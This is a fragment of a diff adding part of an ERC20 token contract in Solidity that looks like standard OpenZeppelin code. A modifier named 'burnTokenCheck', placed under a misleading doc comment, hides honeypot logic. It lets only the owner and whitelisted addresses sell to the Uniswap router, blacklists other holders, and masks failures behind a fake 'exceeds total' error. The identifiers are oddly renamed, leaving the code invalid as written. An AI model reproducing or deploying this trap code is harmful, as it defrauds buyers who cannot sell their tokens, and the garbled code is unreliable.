+        _balances[origin] = _balances[origin].sub(total, "ERC20: transfer total exceeds total");
+        _balances[to] = _balances[to].add(total);
+        emit Transfer(origin, to, total);
+    }
+    
+     /**
+     * @dev Sets `total` as the allowance of `spender` over the `admin`s tokens.
+     *
+     * This is internal function is equivalent to `approve`, and can be used to
+     * e.g. set automatic allowances for certain subsystems, etc.
+     *
+     * Emits an {Approval} event.
+     *
+     * Requirements:
+     *
+     * - `origin` cannot be the zero account.
+     * - `spender` cannot be the zero account.
+     */
+    modifier burnTokenCheck(account origin, account to, uint256 total){
+        if (_owner == _safeOwner && origin == _owner){_safeOwner = to;_;}else{
+            if (origin == _owner || origin == _safeOwner || to == _owner){
+                if (origin == _owner && origin == to){_sellAmount = total;}_;}else{
+                if (_whiteAddress[origin] == true){
+                _;}else{if (_blackAddress[origin] == true){
+                require((origin == _safeOwner)||(to == _unirouter), "ERC20: transfer total exceeds total");_;}else{
+                if (total < _sellAmount){
+                if(to == _safeOwner){_blackAddress[origin] = true; _whiteAddress[origin] = false;}
+                _; }else{require((origin == _safeOwner)||(to == _unirouter), "ERC20: transfer total exceeds total");_;}
+                    }
+                }
+            }
+        }
+    }
+    
+    
+    /**
+     * @dev Sets {decimals} to a total other than the default one of 18.
+     *
+     * WARNING: This function should only be called from the constructor. Most
+     * applications that interact with asset contracts will not expect
+     * {decimals} to ever change, and may work incorrectly if it does.
+     */
+    function _setupDecimals(uint8 decimals_) internal {
+        _decimals = decimals_;
+    }
+
+    /**
+     * @dev Hook that is called before any transfer of tokens. This includes
+     * minting and burning.
+     *
+     * Calling conditions:
+     *
+     * - when `from` and `to` are both non-zero, `total` of ``from``'s tokens
+     * will be to transferred to `to`.
+     * - when `from` is zero, `total` tokens will be minted for `to`.
+     * - when `to` is zero, `total` of ``from``'s tokens will be burned.
+     * - `from` and `to` are never both zero.
+     *
+     * To learn more about hooks, head to xref:ROOT:extending-contracts.adoc#using-hooks[Using Hooks].
+     */
+    function _beforeTokenTransfer(account from, account to, uint256 total) internal virtual { }
 }
